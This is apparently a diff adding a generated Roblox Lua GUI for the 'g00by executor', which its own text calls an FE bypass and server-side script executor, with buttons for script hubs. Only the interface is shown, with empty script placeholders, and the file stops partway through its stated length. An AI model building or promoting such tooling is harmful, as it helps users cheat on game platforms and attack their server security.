@@ -1,0 +1,916 @@
+--[=[
+ d888b  db    db d888888b      .d888b.      db      db    db  .d8b.  
+88' Y8b 88    88   `88'        VP  `8D      88      88    88 d8' `8b 
+88      88    88    88            odD'      88      88    88 88ooo88 
+88  ooo 88    88    88          .88'        88      88    88 88~~~88 
+88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    @uniquadev
+ Y888P  ~Y8888P' Y888888P      888888D      Y88888P ~Y8888P' YP   YP  CONVERTER 
+
+designed using localmaze gui creator
+]=]
+
+local LMG2L = {};
+
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+
+LMG2L["InfoFrame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["InfoFrame_2"]["Visible"] = false;
+LMG2L["InfoFrame_2"]["BorderSizePixel"] = 0;
+LMG2L["InfoFrame_2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["InfoFrame_2"]["Size"] = UDim2.new(0.27037, 0, 0.46277, 0);
+LMG2L["InfoFrame_2"]["Position"] = UDim2.new(0.32778, 0, 0.26596, 0);
+LMG2L["InfoFrame_2"]["Name"] = [[InfoFrame]];
+
+
+LMG2L["UICorner_3"] = Instance.new("UICorner", LMG2L["InfoFrame_2"]);
+
+
+
+LMG2L["Draggable4_4"] = Instance.new("LocalScript", LMG2L["InfoFrame_2"]);
+LMG2L["Draggable4_4"]["Name"] = [[Draggable4]];
+
+
+LMG2L["TextLabel_5"] = Instance.new("TextLabel", LMG2L["InfoFrame_2"]);
+LMG2L["TextLabel_5"]["TextWrapped"] = true;
+LMG2L["TextLabel_5"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_5"]["TextScaled"] = true;
+LMG2L["TextLabel_5"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_5"]["FontFace"] = Font.new([[rbxasset://fonts/families/ComicNeueAngular.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["TextLabel_5"]["Size"] = UDim2.new(1, 0, 0.18966, 0);
+LMG2L["TextLabel_5"]["Text"] = [[Info]];
+
+
+LMG2L["UICorner_6"] = Instance.new("UICorner", LMG2L["TextLabel_5"]);
+
+
+
+LMG2L["UIGradient_7"] = Instance.new("UIGradient", LMG2L["TextLabel_5"]);
+LMG2L["UIGradient_7"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(0, 0, 0)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(255, 255, 255))};
+
+
+LMG2L["UIGradient_8"] = Instance.new("UIGradient", LMG2L["InfoFrame_2"]);
+LMG2L["UIGradient_8"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(255, 255, 255)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(0, 0, 0))};
+
+
+LMG2L["TextLabel2_9"] = Instance.new("TextLabel", LMG2L["InfoFrame_2"]);
+LMG2L["TextLabel2_9"]["TextWrapped"] = true;
+LMG2L["TextLabel2_9"]["TextStrokeTransparency"] = 0;
+LMG2L["TextLabel2_9"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel2_9"]["TextScaled"] = true;
+LMG2L["TextLabel2_9"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel2_9"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel2_9"]["BackgroundTransparency"] = 1;
+LMG2L["TextLabel2_9"]["Size"] = UDim2.new(0.9863, 0, 0.8046, 0);
+LMG2L["TextLabel2_9"]["Text"] = [[It’s FE Bypass Executor and ServerSide Executor. This is executor bypassing FE and executing ServerSide Scripts]];
+LMG2L["TextLabel2_9"]["Name"] = [[TextLabel2]];
+LMG2L["TextLabel2_9"]["Position"] = UDim2.new(0.00685, 0, 0.18966, 0);
+
+
+LMG2L["TextButton_a"] = Instance.new("TextButton", LMG2L["InfoFrame_2"]);
+LMG2L["TextButton_a"]["TextWrapped"] = true;
+LMG2L["TextButton_a"]["BorderSizePixel"] = 0;
+LMG2L["TextButton_a"]["TextScaled"] = true;
+LMG2L["TextButton_a"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextButton_a"]["BackgroundTransparency"] = 1;
+LMG2L["TextButton_a"]["Size"] = UDim2.new(0.10274, 0, 0.08621, 0);
+LMG2L["TextButton_a"]["Text"] = [[X]];
+LMG2L["TextButton_a"]["Position"] = UDim2.new(0.89726, 0, 0, 0);
+
+
+LMG2L["LocalScript_b"] = Instance.new("LocalScript", LMG2L["TextButton_a"]);
+
+
+
+LMG2L["Draggable1_c"] = Instance.new("LocalScript", LMG2L["InfoFrame_2"]);
+LMG2L["Draggable1_c"]["Name"] = [[Draggable1]];
+
+
+LMG2L["CreditsFrame_d"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["CreditsFrame_d"]["Visible"] = false;
+LMG2L["CreditsFrame_d"]["BorderSizePixel"] = 0;
+LMG2L["CreditsFrame_d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["CreditsFrame_d"]["Size"] = UDim2.new(0.27037, 0, 0.46277, 0);
+LMG2L["CreditsFrame_d"]["Position"] = UDim2.new(0.32778, 0, 0.26596, 0);
+LMG2L["CreditsFrame_d"]["Name"] = [[CreditsFrame]];
+
+
+LMG2L["UICorner_e"] = Instance.new("UICorner", LMG2L["CreditsFrame_d"]);
+
+
+
+LMG2L["Draggable4_f"] = Instance.new("LocalScript", LMG2L["CreditsFrame_d"]);
+LMG2L["Draggable4_f"]["Name"] = [[Draggable4]];
+
+
+LMG2L["TextLabel_10"] = Instance.new("TextLabel", LMG2L["CreditsFrame_d"]);
+LMG2L["TextLabel_10"]["TextWrapped"] = true;
+LMG2L["TextLabel_10"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_10"]["TextScaled"] = true;
+LMG2L["TextLabel_10"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_10"]["FontFace"] = Font.new([[rbxasset://fonts/families/ComicNeueAngular.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["TextLabel_10"]["Size"] = UDim2.new(1, 0, 0.18966, 0);
+LMG2L["TextLabel_10"]["Text"] = [[Credits]];
+
+
+LMG2L["UICorner_11"] = Instance.new("UICorner", LMG2L["TextLabel_10"]);
+
+
+
+LMG2L["UIGradient_12"] = Instance.new("UIGradient", LMG2L["TextLabel_10"]);
+LMG2L["UIGradient_12"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(0, 0, 0)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(255, 255, 255))};
+
+
+LMG2L["UIGradient_13"] = Instance.new("UIGradient", LMG2L["CreditsFrame_d"]);
+LMG2L["UIGradient_13"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(255, 255, 255)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(0, 0, 0))};
+
+
+LMG2L["TextLabel2_14"] = Instance.new("TextLabel", LMG2L["CreditsFrame_d"]);
+LMG2L["TextLabel2_14"]["TextWrapped"] = true;
+LMG2L["TextLabel2_14"]["TextStrokeTransparency"] = 0;
+LMG2L["TextLabel2_14"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel2_14"]["TextScaled"] = true;
+LMG2L["TextLabel2_14"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel2_14"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel2_14"]["BackgroundTransparency"] = 1;
+LMG2L["TextLabel2_14"]["Size"] = UDim2.new(0.9863, 0, 0.8046, 0);
+LMG2L["TextLabel2_14"]["Text"] = [[Executor made by Harkinian, g00byd0lan, Chizik and KROPKA602856]];
+LMG2L["TextLabel2_14"]["Name"] = [[TextLabel2]];
+LMG2L["TextLabel2_14"]["Position"] = UDim2.new(0.00685, 0, 0.18966, 0);
+
+
+LMG2L["TextButton_15"] = Instance.new("TextButton", LMG2L["CreditsFrame_d"]);
+LMG2L["TextButton_15"]["TextWrapped"] = true;
+LMG2L["TextButton_15"]["BorderSizePixel"] = 0;
+LMG2L["TextButton_15"]["TextScaled"] = true;
+LMG2L["TextButton_15"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextButton_15"]["BackgroundTransparency"] = 1;
+LMG2L["TextButton_15"]["Size"] = UDim2.new(0.10274, 0, 0.08621, 0);
+LMG2L["TextButton_15"]["Text"] = [[X]];
+LMG2L["TextButton_15"]["Position"] = UDim2.new(0.89726, 0, 0, 0);
+
+
+LMG2L["LocalScript_16"] = Instance.new("LocalScript", LMG2L["TextButton_15"]);
+
+
+
+LMG2L["Draggable1_17"] = Instance.new("LocalScript", LMG2L["CreditsFrame_d"]);
+LMG2L["Draggable1_17"]["Name"] = [[Draggable1]];
+
+
+LMG2L["executor_18"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["executor_18"]["Active"] = true;
+LMG2L["executor_18"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["executor_18"]["Selectable"] = true;
+LMG2L["executor_18"]["Size"] = UDim2.new(0.65556, 0, 0.40691, 0);
+LMG2L["executor_18"]["Position"] = UDim2.new(0.00926, 0, 0.30851, 0);
+LMG2L["executor_18"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["executor_18"]["Name"] = [[executor]];
+
+
+LMG2L["InfoButton_19"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["InfoButton_19"]["TextWrapped"] = true;
+LMG2L["InfoButton_19"]["TextStrokeTransparency"] = 0;
+LMG2L["InfoButton_19"]["BorderSizePixel"] = 0;
+LMG2L["InfoButton_19"]["TextScaled"] = true;
+LMG2L["InfoButton_19"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["InfoButton_19"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["InfoButton_19"]["Size"] = UDim2.new(0.13559, 0, 0.09804, 0);
+LMG2L["InfoButton_19"]["Text"] = [[Info]];
+LMG2L["InfoButton_19"]["Name"] = [[InfoButton]];
+LMG2L["InfoButton_19"]["Position"] = UDim2.new(0.5452, 0, 0.00654, 0);
+
+
+LMG2L["UICorner_1a"] = Instance.new("UICorner", LMG2L["InfoButton_19"]);
+
+
+
+LMG2L["UIGradient_1b"] = Instance.new("UIGradient", LMG2L["InfoButton_19"]);
+LMG2L["UIGradient_1b"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["LocalScript_1c"] = Instance.new("LocalScript", LMG2L["InfoButton_19"]);
+
+
+
+LMG2L["FEBypass_1d"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["FEBypass_1d"]["TextWrapped"] = true;
+LMG2L["FEBypass_1d"]["BorderSizePixel"] = 2;
+LMG2L["FEBypass_1d"]["TextScaled"] = true;
+LMG2L["FEBypass_1d"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["FEBypass_1d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["FEBypass_1d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["FEBypass_1d"]["Size"] = UDim2.new(0.15254, 0, 0.20261, 0);
+LMG2L["FEBypass_1d"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["FEBypass_1d"]["Text"] = [[FE Bypass]];
+LMG2L["FEBypass_1d"]["Name"] = [[FEBypass]];
+LMG2L["FEBypass_1d"]["Position"] = UDim2.new(0.60612, 0, 0.58456, 0);
+
+
+LMG2L["LocalScript_1e"] = Instance.new("LocalScript", LMG2L["FEBypass_1d"]);
+
+
+
+LMG2L["LocalScript3_1f"] = Instance.new("LocalScript", LMG2L["FEBypass_1d"]);
+LMG2L["LocalScript3_1f"]["Name"] = [[LocalScript3]];
+
+
+LMG2L["UICorner_20"] = Instance.new("UICorner", LMG2L["FEBypass_1d"]);
+
+
+
+LMG2L["LocalScript2_21"] = Instance.new("LocalScript", LMG2L["FEBypass_1d"]);
+LMG2L["LocalScript2_21"]["Name"] = [[LocalScript2]];
+
+
+LMG2L["LocalScript4_22"] = Instance.new("LocalScript", LMG2L["FEBypass_1d"]);
+LMG2L["LocalScript4_22"]["Name"] = [[LocalScript4]];
+
+
+LMG2L["UIGradient_23"] = Instance.new("UIGradient", LMG2L["FEBypass_1d"]);
+LMG2L["UIGradient_23"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["Draggable1_24"] = Instance.new("LocalScript", LMG2L["executor_18"]);
+LMG2L["Draggable1_24"]["Name"] = [[Draggable1]];
+
+
+LMG2L["XButton_25"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["XButton_25"]["TextWrapped"] = true;
+LMG2L["XButton_25"]["BorderSizePixel"] = 0;
+LMG2L["XButton_25"]["TextScaled"] = true;
+LMG2L["XButton_25"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["XButton_25"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["XButton_25"]["Size"] = UDim2.new(0.0452, 0, 0.0915, 0);
+LMG2L["XButton_25"]["Text"] = [[X]];
+LMG2L["XButton_25"]["Name"] = [[XButton]];
+LMG2L["XButton_25"]["Position"] = UDim2.new(0.70621, 0, 0.01307, 0);
+
+
+LMG2L["UICorner_26"] = Instance.new("UICorner", LMG2L["XButton_25"]);
+
+
+
+LMG2L["UIGradient_27"] = Instance.new("UIGradient", LMG2L["XButton_25"]);
+LMG2L["UIGradient_27"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["LocalScript_28"] = Instance.new("LocalScript", LMG2L["XButton_25"]);
+
+
+
+LMG2L["Clear_29"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["Clear_29"]["TextWrapped"] = true;
+LMG2L["Clear_29"]["BorderSizePixel"] = 2;
+LMG2L["Clear_29"]["TextScaled"] = true;
+LMG2L["Clear_29"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Clear_29"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Clear_29"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["Clear_29"]["Size"] = UDim2.new(0.15537, 0, 0.20915, 0);
+LMG2L["Clear_29"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Clear_29"]["Text"] = [[CLEAR]];
+LMG2L["Clear_29"]["Name"] = [[Clear]];
+LMG2L["Clear_29"]["Position"] = UDim2.new(0.6033, 0, 0.35458, 0);
+
+
+LMG2L["UICorner_2a"] = Instance.new("UICorner", LMG2L["Clear_29"]);
+
+
+
+LMG2L["LocalScript_2b"] = Instance.new("LocalScript", LMG2L["Clear_29"]);
+
+
+
+LMG2L["UIGradient_2c"] = Instance.new("UIGradient", LMG2L["Clear_29"]);
+LMG2L["UIGradient_2c"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["CreditsButton_2d"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["CreditsButton_2d"]["TextWrapped"] = true;
+LMG2L["CreditsButton_2d"]["TextStrokeTransparency"] = 0;
+LMG2L["CreditsButton_2d"]["BorderSizePixel"] = 0;
+LMG2L["CreditsButton_2d"]["TextScaled"] = true;
+LMG2L["CreditsButton_2d"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["CreditsButton_2d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["CreditsButton_2d"]["Size"] = UDim2.new(0.15254, 0, 0.09804, 0);
+LMG2L["CreditsButton_2d"]["Text"] = [[Credits]];
+LMG2L["CreditsButton_2d"]["Name"] = [[CreditsButton]];
+LMG2L["CreditsButton_2d"]["Position"] = UDim2.new(0.37006, 0, 0.00654, 0);
+
+
+LMG2L["UICorner_2e"] = Instance.new("UICorner", LMG2L["CreditsButton_2d"]);
+
+
+
+LMG2L["UIGradient_2f"] = Instance.new("UIGradient", LMG2L["CreditsButton_2d"]);
+LMG2L["UIGradient_2f"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["LocalScript_30"] = Instance.new("LocalScript", LMG2L["CreditsButton_2d"]);
+
+
+
+LMG2L["NameFrame_31"] = Instance.new("Frame", LMG2L["executor_18"]);
+LMG2L["NameFrame_31"]["BorderSizePixel"] = 0;
+LMG2L["NameFrame_31"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["NameFrame_31"]["Size"] = UDim2.new(0.33333, 0, 0.09804, 0);
+LMG2L["NameFrame_31"]["Position"] = UDim2.new(0.00847, 0, 0.00654, 0);
+LMG2L["NameFrame_31"]["Name"] = [[NameFrame]];
+
+
+LMG2L["UICorner_32"] = Instance.new("UICorner", LMG2L["NameFrame_31"]);
+
+
+
+LMG2L["Name_33"] = Instance.new("TextLabel", LMG2L["NameFrame_31"]);
+LMG2L["Name_33"]["TextWrapped"] = true;
+LMG2L["Name_33"]["TextStrokeTransparency"] = 0;
+LMG2L["Name_33"]["BorderSizePixel"] = 0;
+LMG2L["Name_33"]["TextScaled"] = true;
+LMG2L["Name_33"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Name_33"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["Name_33"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Name_33"]["BackgroundTransparency"] = 1;
+LMG2L["Name_33"]["Size"] = UDim2.new(1, 0, 1, 0);
+LMG2L["Name_33"]["Text"] = [[g00by executor]];
+LMG2L["Name_33"]["Name"] = [[Name]];
+LMG2L["Name_33"]["Position"] = UDim2.new(0.00308, 0, -0.025, 0);
+
+
+LMG2L["UIGradient_34"] = Instance.new("UIGradient", LMG2L["Name_33"]);
+LMG2L["UIGradient_34"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(0, 0, 0)),ColorSequenceKeypoint.new(0.216, Color3.fromRGB(0, 0, 0)),ColorSequenceKeypoint.new(0.869, Color3.fromRGB(255, 255, 255)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(255, 255, 255))};
+
+
+LMG2L["UIGradient_35"] = Instance.new("UIGradient", LMG2L["NameFrame_31"]);
+LMG2L["UIGradient_35"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(255, 255, 255)),ColorSequenceKeypoint.new(0.216, Color3.fromRGB(255, 255, 255)),ColorSequenceKeypoint.new(0.869, Color3.fromRGB(34, 34, 34)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(34, 34, 34))};
+
+
+LMG2L["UICorner_36"] = Instance.new("UICorner", LMG2L["executor_18"]);
+
+
+
+LMG2L["ScriptsFrame_37"] = Instance.new("Frame", LMG2L["executor_18"]);
+LMG2L["ScriptsFrame_37"]["BorderSizePixel"] = 0;
+LMG2L["ScriptsFrame_37"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["ScriptsFrame_37"]["Size"] = UDim2.new(0.20621, 0, 0.94771, 0);
+LMG2L["ScriptsFrame_37"]["Position"] = UDim2.new(0.77119, 0, 0.01961, 0);
+LMG2L["ScriptsFrame_37"]["Name"] = [[ScriptsFrame]];
+
+
+LMG2L["UICorner_38"] = Instance.new("UICorner", LMG2L["ScriptsFrame_37"]);
+
+
+
+LMG2L["R6_39"] = Instance.new("TextButton", LMG2L["ScriptsFrame_37"]);
+LMG2L["R6_39"]["TextWrapped"] = true;
+LMG2L["R6_39"]["BorderSizePixel"] = 2;
+LMG2L["R6_39"]["TextScaled"] = true;
+LMG2L["R6_39"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["R6_39"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["R6_39"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["R6_39"]["Size"] = UDim2.new(0.91781, 0, 0.13103, 0);
+LMG2L["R6_39"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["R6_39"]["Text"] = [[R6]];
+LMG2L["R6_39"]["Name"] = [[R6]];
+LMG2L["R6_39"]["Position"] = UDim2.new(0.04436, 0, 0.48525, 0);
+
+
+LMG2L["UICorner_3a"] = Instance.new("UICorner", LMG2L["R6_39"]);
+
+
+
+LMG2L["LocalScript_3b"] = Instance.new("LocalScript", LMG2L["R6_39"]);
+
+
+
+LMG2L["UIGradient_3c"] = Instance.new("UIGradient", LMG2L["R6_39"]);
+LMG2L["UIGradient_3c"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["UIGradient_3d"] = Instance.new("UIGradient", LMG2L["ScriptsFrame_37"]);
+LMG2L["UIGradient_3d"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(0, 0, 0)),ColorSequenceKeypoint.new(0.931, Color3.fromRGB(160, 160, 160)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(151, 151, 151))};
+
+
+LMG2L["HDRanker_3e"] = Instance.new("TextButton", LMG2L["ScriptsFrame_37"]);
+LMG2L["HDRanker_3e"]["TextWrapped"] = true;
+LMG2L["HDRanker_3e"]["BorderSizePixel"] = 2;
+LMG2L["HDRanker_3e"]["TextScaled"] = true;
+LMG2L["HDRanker_3e"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["HDRanker_3e"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["HDRanker_3e"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["HDRanker_3e"]["Size"] = UDim2.new(0.93151, 0, 0.13103, 0);
+LMG2L["HDRanker_3e"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["HDRanker_3e"]["Text"] = [[HD Ranker]];
+LMG2L["HDRanker_3e"]["Name"] = [[HDRanker]];
+LMG2L["HDRanker_3e"]["Position"] = UDim2.new(0.04436, 0, 0.02318, 0);
+
+
+LMG2L["UICorner_3f"] = Instance.new("UICorner", LMG2L["HDRanker_3e"]);
+
+
+
+LMG2L["LocalScript_40"] = Instance.new("LocalScript", LMG2L["HDRanker_3e"]);
+
+
+
+LMG2L["UIGradient_41"] = Instance.new("UIGradient", LMG2L["HDRanker_3e"]);
+LMG2L["UIGradient_41"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["Repobiloria_42"] = Instance.new("TextButton", LMG2L["ScriptsFrame_37"]);
+LMG2L["Repobiloria_42"]["TextWrapped"] = true;
+LMG2L["Repobiloria_42"]["BorderSizePixel"] = 2;
+LMG2L["Repobiloria_42"]["TextScaled"] = true;
+LMG2L["Repobiloria_42"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Repobiloria_42"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Repobiloria_42"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["Repobiloria_42"]["Size"] = UDim2.new(0.93151, 0, 0.13103, 0);
+LMG2L["Repobiloria_42"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Repobiloria_42"]["Text"] = [[Repobiloria]];
+LMG2L["Repobiloria_42"]["Name"] = [[Repobiloria]];
+LMG2L["Repobiloria_42"]["Position"] = UDim2.new(0.04436, 0, 0.1749, 0);
+
+
+LMG2L["UICorner_43"] = Instance.new("UICorner", LMG2L["Repobiloria_42"]);
+
+
+
+LMG2L["LocalScript_44"] = Instance.new("LocalScript", LMG2L["Repobiloria_42"]);
+
+
+
+LMG2L["UIGradient_45"] = Instance.new("UIGradient", LMG2L["Repobiloria_42"]);
+LMG2L["UIGradient_45"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["HappyHubSS_46"] = Instance.new("TextButton", LMG2L["ScriptsFrame_37"]);
+LMG2L["HappyHubSS_46"]["TextWrapped"] = true;
+LMG2L["HappyHubSS_46"]["BorderSizePixel"] = 2;
+LMG2L["HappyHubSS_46"]["TextScaled"] = true;
+LMG2L["HappyHubSS_46"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["HappyHubSS_46"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["HappyHubSS_46"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["HappyHubSS_46"]["Size"] = UDim2.new(0.93151, 0, 0.13103, 0);
+LMG2L["HappyHubSS_46"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["HappyHubSS_46"]["Text"] = [[HappyHub SS]];
+LMG2L["HappyHubSS_46"]["Name"] = [[HappyHubSS]];
+LMG2L["HappyHubSS_46"]["Position"] = UDim2.new(0.04436, 0, 0.32663, 0);
+
+
+LMG2L["UICorner_47"] = Instance.new("UICorner", LMG2L["HappyHubSS_46"]);
+
+
+
+LMG2L["LocalScript_48"] = Instance.new("LocalScript", LMG2L["HappyHubSS_46"]);
+
+
+
+LMG2L["UIGradient_49"] = Instance.new("UIGradient", LMG2L["HappyHubSS_46"]);
+LMG2L["UIGradient_49"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.402, Color3.fromRGB(184, 184, 184)),ColorSequenceKeypoint.new(0.876, Color3.fromRGB(97, 97, 97)),ColorSequenceKeypoint.new(0.965, Color3.fromRGB(65, 65, 65)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(65, 65, 65))};
+
+
+LMG2L["FEChecker_4a"] = Instance.new("TextButton", LMG2L["executor_18"]);
+LMG2L["FEChecker_4a"]["TextWrapped"] = true;
+LMG2L["FEChecker_4a"]["BorderSizePixel"] = 2;
+LMG2L["FEChecker_4a"]["TextScaled"] = true;
+LMG2L["FEChecker_4a"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["FEChecker_4a"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
